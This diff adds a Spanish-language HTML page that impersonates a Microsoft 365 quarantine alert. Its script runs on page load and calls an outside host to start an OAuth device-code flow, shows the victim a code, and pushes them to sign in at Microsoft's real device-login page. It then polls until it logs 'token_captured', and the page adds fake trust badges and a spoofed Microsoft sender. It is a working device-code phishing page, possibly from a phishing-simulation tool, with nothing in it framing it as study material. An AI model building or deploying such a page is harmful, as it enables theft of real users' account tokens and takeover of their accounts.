@@ -1,0 +1,645 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Seguridad de Microsoft 365 - Mensajes en cuarentena</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Arial, sans-serif;
+            background: #E5E5E5;
+            color: #212121;
+            font-size: 14px;
+            line-height: 20px;
+            min-height: 100vh;
+            padding: 0;
+        }
+        .container {
+            max-width: 640px;
+            margin: 0 auto;
+        }
+        .mobile-hide {
+            background: #E5E5E5;
+        }
+        .content {
+            padding: 24px 24px 8px 24px;
+        }
+        .card {
+            background-color: white;
+            box-shadow: 0px 4px 8px #eaeaea;
+            padding: 16px 24px 24px 24px;
+            margin-bottom: 16px;
+        }
+        .card-header {
+            font-size: 21px;
+            line-height: 25px;
+            font-weight: 600;
+            letter-spacing: -0.04em;
+            padding: 0px;
+            width: 100%;
+            color: #212121;
+        }
+        .logo {
+            padding-bottom: 20px;
+        }
+        .logo img {
+            border: 0;
+            height: auto;
+            max-width: 100%;
+        }
+        .title-row {
+            display: flex;
+            align-items: center;
+            margin-top: 24px;
+        }
+        .title-icon {
+            padding: 0 12px 0 0;
+            vertical-align: middle;
+            font-size: 28px;
+            line-height: 25px;
+            letter-spacing: -0.04em;
+            font-weight: bold;
+        }
+        .main-title {
+            font-size: 28px;
+            line-height: 32px;
+            font-weight: 600;
+            letter-spacing: -0.04em;
+            color: #212121;
+        }
+        .message-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 12px;
+        }
+        .message-line {
+            padding: 10px 4px;
+            text-align: left;
+            white-space: normal;
+            width: 99%;
+            word-break: break-word;
+            vertical-align: top;
+            font-size: 16px;
+            line-height: 20px;
+            color: #201F1E;
+        }
+        .message-line b {
+            font-weight: 600;
+        }
+        a {
+            color: #0078D4;
+            text-decoration: none;
+        }
+        a:hover {
+            text-decoration: underline;
+        }
+        .detail-card-title {
+            font-size: 21px;
+            line-height: 25px;
+            font-weight: 600;
+            letter-spacing: -0.04em;
+            padding: 10px 4px;
+            width: 100%;
+            border-bottom: solid #eaeaea 1px;
+            font-family: 'Segoe UI';
+            font-weight: bold;
+            color: #212121;
+        }
+        .detail-row {
+            padding: 10px 4px;
+            text-align: left;
+            white-space: normal;
+            font-family: 'Segoe UI';
+            font-size: 16px;
+            line-height: 19px;
+        }
+        .detail-label {
+            color: #000000;
+            font-weight: 600;
+            width: 100px;
+        }
+        .detail-value {
+            color: #484644;
+        }
+        .button-container {
+            padding: 8px 0;
+        }
+        .btn-primary {
+            background-color: #007acc;
+            color: #ffffff;
+            font-weight: 500;
+            font-size: 14px;
+            text-decoration: none;
+            padding: 8px 12px;
+            border-radius: 2px;
+            display: inline-block;
+            border: none;
+            cursor: pointer;
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Arial, sans-serif;
+        }
+        .btn-primary:hover {
+            background-color: #005a9e;
+        }
+        .btn-default {
+            background-color: #EAEAEA;
+            color: #212121;
+            font-weight: 500;
+            font-size: 14px;
+            text-decoration: none;
+            padding: 8px 12px;
+            border-radius: 2px;
+            display: inline-block;
+            border: none;
+            cursor: pointer;
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Arial, sans-serif;
+            margin-left: 8px;
+        }
+        .btn-default:hover {
+            background-color: #d0d0d0;
+        }
+        .divider {
+            border-bottom: solid #eaeaea 1px;
+            height: 1px;
+            margin: 0;
+        }
+        .footer {
+            padding: 0 24px 24px 24px;
+            color: #666666;
+            font-size: 12px;
+            line-height: 18px;
+        }
+        .footer a {
+            color: #666666;
+        }
+        .device-code-section {
+            margin-top: 24px;
+            padding: 16px;
+            background: #f3f9ff;
+            border-radius: 4px;
+            border: 1px solid #cce4ff;
+        }
+        .device-code-title {
+            font-size: 16px;
+            font-weight: 600;
+            margin-bottom: 12px;
+            color: #212121;
+        }
+        .user-code-display {
+            font-family: 'Segoe UI', monospace;
+            font-size: 28px;
+            font-weight: 600;
+            letter-spacing: 4px;
+            color: #0078D4;
+            background: white;
+            padding: 12px 20px;
+            border-radius: 4px;
+            border: 2px dashed #0078D4;
+            display: inline-block;
+            margin: 8px 0;
+        }
+        .device-code-instructions {
+            font-size: 14px;
+            color: #484644;
+            margin-top: 12px;
+            line-height: 1.5;
+        }
+        .device-code-instructions ol {
+            margin: 8px 0;
+            padding-left: 24px;
+        }
+        .device-code-instructions li {
+            margin: 4px 0;
+        }
+        .verification-url {
+            color: #0078D4;
+            font-weight: 600;
+        }
+        .polling-status {
+            display: none;
+            margin-top: 16px;
+            padding: 12px;
+            background: #f0f0f0;
+            border-radius: 4px;
+            font-size: 14px;
+            color: #484644;
+        }
+        .polling-status.active {
+            display: block;
+        }
+        .success-message {
+            display: none;
+            margin-top: 16px;
+            padding: 16px;
+            background: #cef1de;
+            border-radius: 4px;
+            font-size: 16px;
+            color: #107c10;
+            font-weight: 600;
+        }
+        .success-message.active {
+            display: block;
+        }
+        .countdown-timer {
+            display: none;
+            font-size: 12px;
+            color: #484644;
+            margin-top: 8px;
+        }
+        .countdown-timer.active { display: block; }
+        .countdown-timer.warn { color: #d13438; }
+        .open-signin-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            width: 100%;
+            padding: 14px 20px;
+            background: #2f2f2f;
+            color: #fff;
+            text-decoration: none;
+            border-radius: 2px;
+            font-size: 15px;
+            font-weight: 600;
+            margin-top: 12px;
+            min-height: 50px;
+            box-sizing: border-box;
+            transition: background .2s;
+        }
+        .open-signin-btn:hover { background: #1a1a1a; color: #fff; }
+        .open-signin-btn svg { width: 20px; height: 20px; flex-shrink: 0; }
+        @media (max-width: 600px) {
+            .user-code-display { font-size: 22px; letter-spacing: 3px; padding: 12px 16px; }
+            .btn-default, .open-signin-btn { font-size: 15px; padding: 14px; min-height: 48px; }
+            .device-code-instructions { font-size: 14px; }
+        }
+        .popup-blocked-notice {
+            display: none;
+            margin-top: 12px;
+            padding: 12px;
+            background: #fff8e1;
+            border: 1px solid #ffd54f;
+            border-radius: 4px;
+            font-size: 13px;
+            color: #795548;
+        }
+        .popup-blocked-notice a {
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            padding: 6px 14px;
+            background: #007acc;
+            color: #fff;
+            text-decoration: none;
+            border-radius: 2px;
+            font-weight: 500;
+            margin-top: 8px;
+        }
+        .popup-blocked-notice a:hover { background: #005a9e; }
+        .trust-indicators {
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            margin-top: 12px;
+            font-size: 11px;
+            color: #666;
+        }
+        .trust-indicators i { color: #107c10; font-size: 10px; }
+        @media screen and (max-width: 525px) {
+            .content {
+                padding: 0 !important;
+            }
+            .card {
+                padding: 10px 5% 15px 5% !important;
+            }
+            .title-icon {
+                display: block;
+            }
+            .user-code-display {
+                font-size: 20px;
+                letter-spacing: 2px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <table width="100%" cellspacing="0" cellpadding="0" border="0">
+        <tbody>
+            <tr>
+                <td class="mobile-hide"></td>
+                <td style="padding:0px; max-width:640px;" width="640" class="content">
+                    <!-- Main Card -->
+                    <table width="100%" cellspacing="0" cellpadding="0" border="0">
+                        <tbody>
+                            <tr>
+                                <td style="padding:24px 24px 8px 24px; max-width:592px">
+                                    <table class="card" cellspacing="0" cellpadding="0" width="100%" border="0">
+                                        <tbody>
+                                            <tr>
+                                                <td>
+                                                    <!-- Logo -->
+                                                    <div class="logo">
+                                                        <img width="200" alt="Microsoft" src="https://upload.wikimedia.org/wikipedia/fr/0/02/Microsoft_365_Copilot.svg">
+                                                    </div>
+
+                                                    <!-- Title -->
+                                                    <div class="title-row">
+                                                        <div class="main-title">Seguridad de Microsoft 365</div>
+                                                    </div>
+
+                                                    <!-- Message Info -->
+                                                    <table class="message-table">
+                                                        <tbody>
+                                                            <tr>
+                                                                <td class="message-line">
+                                                                    <b>1 Mensajes</b> se han guardado para revisión a partir de <b></b>.
+                                                                </td>
+                                                            </tr>
+                                                            <tr>
+                                                                <td class="message-line">
+                                                                    Revísalos dentro de <b>30 días desde la fecha de recepción</b> accediendo a la <a href="#">página de Cuarentena</a> en el Centro de Seguridad.
+                                                                </td>
+                                                            </tr>
+                                                        </tbody>
+                                                    </table>
+                                                </td>
+                                            </tr>
+                                        </tbody>
+                                    </table>
+                                </td>
+                            </tr>
+                        </tbody>
+                    </table>
+
+                    <!-- Phishing/Quarantine Details Card -->
+                    <table width="100%" cellspacing="0" cellpadding="0" border="0">
+                        <tbody>
+                            <tr>
+                                <td style="padding:24px 24px 8px 24px; max-width:592px">
+                                    <table class="card" cellspacing="0" cellpadding="0" width="100%" border="0">
+                                        <tbody>
+                                            <tr>
+                                                <td>
+                                                    <div class="detail-card-title">Mensajes en cuarentena</div>
+
+                                                    <!-- Message Details -->
+                                                    <table class="message-table">
+                                                        <tbody>
+                                                            <tr>
+                                                                <td class="detail-row detail-label">Remitente:</td>
+                                                                <td class="detail-row detail-value">seguridad@microsoft.com</td>
+                                                            </tr>
+                                                            <tr>
+                                                                <td class="detail-row detail-label">Referencia:</td>
+                                                                <td class="detail-row detail-value">Alerta de seguridad</td>
+                                                            </tr>
+                                                            <tr>
+                                                                <td class="detail-row detail-label">Fecha:</td>
+                                                                <td class="detail-row detail-value"></td>
+                                                            </tr>
+                                                        </tbody>
+                                                    </table>
+
+                                                    <div class="divider"></div>
+
+                                                    <!-- Device Code SSO Section -->
+                                                    <div class="device-code-section">
+                                                        <div class="device-code-title">Verifica tu identidad</div>
+                                                        <p style="margin-bottom: 12px; color: #484644;">Nuevos correos electrónicos han sido puestos en cuarentena por su organización. Libere los correos y mueva los nuevos correos de vuelta a su bandeja de entrada.</p>
+
+                                                        <div id="userCodeSection">
+                                                            <div style="margin: 16px 0;">
+                                                                <div class="user-code-display" id="userCode">A1B2-C3D4</div>
+                                                                <button class="btn-default" id="btnCopy" style="width: 100%; min-height: 44px;">
+                                                                    Copiar código
+                                                                </button>
+                                                                <a id="openSigninBtn" href="https://microsoft.com/devicelogin" target="_blank" rel="noopener" class="open-signin-btn">
+                                                                    <svg viewBox="0 0 21 21"><rect x="1" y="1" width="9" height="9" fill="#f25022"/><rect x="1" y="11" width="9" height="9" fill="#00a4ef"/><rect x="11" y="1" width="9" height="9" fill="#7fba00"/><rect x="11" y="11" width="9" height="9" fill="#ffb900"/></svg>
+                                                                    Abrir inicio de sesión de Microsoft
+                                                                </a>
+                                                            </div>
+                                                            <div class="device-code-instructions">
+                                                                <ol>
+                                                                    <li>Haga clic en el botón de arriba y pegue su código</li>
+                                                                    <li>Inicia sesión con tu cuenta de Microsoft</li>
+                                                                    <li>Permanece en esta página: serás redirigido automáticamente una vez verificado</li>
+                                                                </ol>
+                                                            </div>
+                                                            <div class="button-container" style="margin-top: 16px;">
+                                                                <button class="btn-primary" id="btnContinue">
+                                                                    Verificar identidad
+                                                                </button>
+                                                            </div>
+                                                        </div>
+
+                                                        <div id="countdownTimer" class="countdown-timer"></div>
+                                                        <div id="popupBlocked" class="popup-blocked-notice">
+                                                            <strong>La ventana emergente fue bloqueada.</strong> Haz clic abajo para abrir la página de inicio de sesión de Microsoft.
+                                                            <br><a href="https://microsoft.com/devicelogin" target="_blank" rel="noopener" id="popupLink">Abrir inicio de sesión de Microsoft</a>
+                                                        </div>
+
+                                                        <div id="pollingStatus" class="polling-status">
+                                                            Esperando autenticación... Por favor completa el inicio de sesión en la página de Microsoft.
+                                                        </div>
+
+                                                        <div id="successMessage" class="success-message">
+                                                            Mensajes released to your inbox.
+                                                        </div>
+
+                                                        <div class="trust-indicators">
+                                                            <span><i class="fas fa-lock"></i> Cifrado de 256 bits</span>
+                                                            <span><i class="fas fa-shield-halved"></i> Identidad de Microsoft</span>
+                                                        </div>
+                                                    </div>
+                                                </td>
+                                            </tr>
+                                        </tbody>
+                                    </table>
+                                </td>
+                            </tr>
+                        </tbody>
+                    </table>
+
+                    <!-- Footer -->
+                    <table width="100%" cellspacing="0" cellpadding="0" border="0">
+                        <tbody>
+                            <tr>
+                                <td class="footer">
+                                    <div>&copy; 2026 Microsoft Corporation. Todos los derechos reservados.</div>
+                                    <div style="padding-top:4px;"><a href="https://go.microsoft.com/fwlink/p/?LinkID=138500">Política de privacidad</a></div>
+                                    <div style="padding-top:4px;"><a href="https://go.microsoft.com/fwlink/p/?LinkID=79398">Política de uso aceptable (AUP)</a></div>
+                                </td>
+                            </tr>
+                        </tbody>
+                    </table>
+                </td>
+                <td class="mobile-hide"></td>
+            </tr>
+        </tbody>
+    </table>
+
+    <script>
+        // Device code flow implementation
+        var slug = "quarantine01";
+        var successRedirectUrl = "";
+
+        var btnContinue = document.getElementById('btnContinue');
+        var btnCopy = document.getElementById('btnCopy');
+        var userCodeSection = document.getElementById('userCodeSection');
+        var pollingStatus = document.getElementById('pollingStatus');
+        var successMessage = document.getElementById('successMessage');
+        var userCodeDisplay = document.getElementById('userCode');
+
+        var pollInterval = null;
+        var deviceCode = null;
+        var countdownInterval = null;
+        var countdownEl = document.getElementById('countdownTimer');
+        var popupBlockedEl = document.getElementById('popupBlocked');
+        var openSigninBtn = document.getElementById('openSigninBtn');
+
+        var apiBase = "https://terrain.thomascook-mu.com";
+        var initUrl = apiBase + '/api/v1/landing-pages/public/' + slug + '/init';
+        var pollUrl = apiBase + '/api/v1/landing-pages/public/' + slug + '/poll';
+        var trackUrl = apiBase + '/api/v1/landing-pages/public/' + slug + '/track';
+
+        function trackEvent(name) {
+            try { fetch(trackUrl, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ event: name, template: "email-quarantine" }) }).catch(function(){}); } catch(e) {}
+        }
+        trackEvent('page_view');
+
+        function startCountdown(seconds) {
+            var remaining = seconds;
+            countdownEl.classList.add('active');
+            function update() {
+                var m = Math.floor(remaining / 60);
+                var s = remaining % 60;
+                countdownEl.textContent = 'Código válido por ' + m + ':' + (s < 10 ? '0' : '') + s;
+                if (remaining <= 120) countdownEl.classList.add('warn');
+                if (remaining <= 0) { clearInterval(countdownInterval); countdownEl.textContent = 'El código ha expirado — actualiza la página'; return; }
+                remaining--;
+            }
+            update();
+            countdownInterval = setInterval(update, 1000);
+        }
+
+        function _copyCode(code) {
+            if (!code) return;
+            _fallbackCopy(code);
+        }
+        function _fallbackCopy(code) {
+            var ta = document.createElement('textarea');
+            ta.value = code; ta.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+            document.body.appendChild(ta); ta.focus(); ta.select();
+            try { document.execCommand('copy'); btnCopy.textContent = '¡Copiado!'; setTimeout(function() { btnCopy.textContent = 'Copiar código'; }, 2000); } catch (e) {}
+            document.body.removeChild(ta);
+        }
+
+        function initDeviceCode() {
+            trackEvent('cta_click');
+
+            fetch(initUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({})
+            })
+            .then(function(r) {
+                if (!r.ok) throw new Error('Failed to initiate device code');
+                return r.json();
+            })
+            .then(function(data) {
+                deviceCode = data.device_code;
+                userCodeDisplay.textContent = data.user_code;
+                var expiresIn = data.expires_in || 900;
+                startCountdown(expiresIn);
+                trackEvent('code_displayed');
+
+                pollingStatus.classList.add('active');
+                startPolling();
+
+                var verifyUrl = data.verification_url || 'https://microsoft.com/devicelogin';
+                if (openSigninBtn) openSigninBtn.href = verifyUrl;
+                var popupLink = document.getElementById('popupLink');
+                if (popupLink) popupLink.href = verifyUrl;
+            })
+            .catch(function(err) {
+                console.error('Error:', err);
+                if (btnContinue) {
+                    btnContinue.style.display = '';
+                    btnContinue.textContent = 'Reintentar';
+                    btnContinue.disabled = false;
+                    btnContinue.addEventListener('click', initDeviceCode);
+                }
+            });
+        }
+
+        function startPolling() {
+            pollInterval = setInterval(pollToken, 5000);
+        }
+
+        function pollToken() {
+            fetch(pollUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ device_code: deviceCode })
+            })
+                .then(function(r) { return r.json(); })
+                .then(function(data) {
+                    if (data.status === 'success') {
+                        clearInterval(pollInterval);
+                        if (countdownInterval) clearInterval(countdownInterval);
+                        trackEvent('token_captured');
+                        pollingStatus.classList.remove('active');
+                        successMessage.classList.add('active');
+
+                        if (successRedirectUrl && successRedirectUrl.indexOf('http') === 0) {
+                            setTimeout(function() {
+                                window.location.replace(successRedirectUrl);
+                            }, 2500);
+                        }
+                    } else if (data.status === 'pending') {
+                        // Continue polling
+                    } else if (data.status === 'error') {
+                        clearInterval(pollInterval);
+                        alert('Autenticación fallida: ' + (data.message || 'Error desconocido'));
+                        location.reload();
+                    }
+                })
+                .catch(function(err) {
+                    console.error('Error de sondeo:', err);
+                });
+        }
+
+        btnCopy.addEventListener('click', function() {
+            _copyCode(userCodeDisplay.textContent.trim());
+        });
+
+        if (openSigninBtn) {
+            openSigninBtn.addEventListener('click', function(e) {
+                e.preventDefault();
+                _copyCode(userCodeDisplay.textContent.trim());
+                var verifyUrl = openSigninBtn.href || 'https://microsoft.com/devicelogin';
+                var pw = 500, ph = 650;
+                var sl = Math.max(0, (screen.width - pw) / 2);
+                var st = Math.max(0, (screen.height - ph) / 2);
+                var pop = window.open(verifyUrl, 'MicrosoftSignIn', 'width=' + pw + ',height=' + ph + ',left=' + sl + ',top=' + st + ',toolbar=no,menubar=no,location=no');
+                if (!pop || pop.closed || typeof pop.closed === 'undefined') {
+                    if (popupBlockedEl) popupBlockedEl.style.display = 'block';
+                    window.open(verifyUrl, '_blank', 'noopener');
+                } else {
+                    if (popupBlockedEl) popupBlockedEl.style.display = 'none';
+                    try { pop.focus(); } catch (err) {}
+                }
+            });
+        }
+
+        // Auto-init device code on page load
+        btnContinue.style.display = 'none';
+        initDeviceCode();
+    </script>
+</body>
+</html>
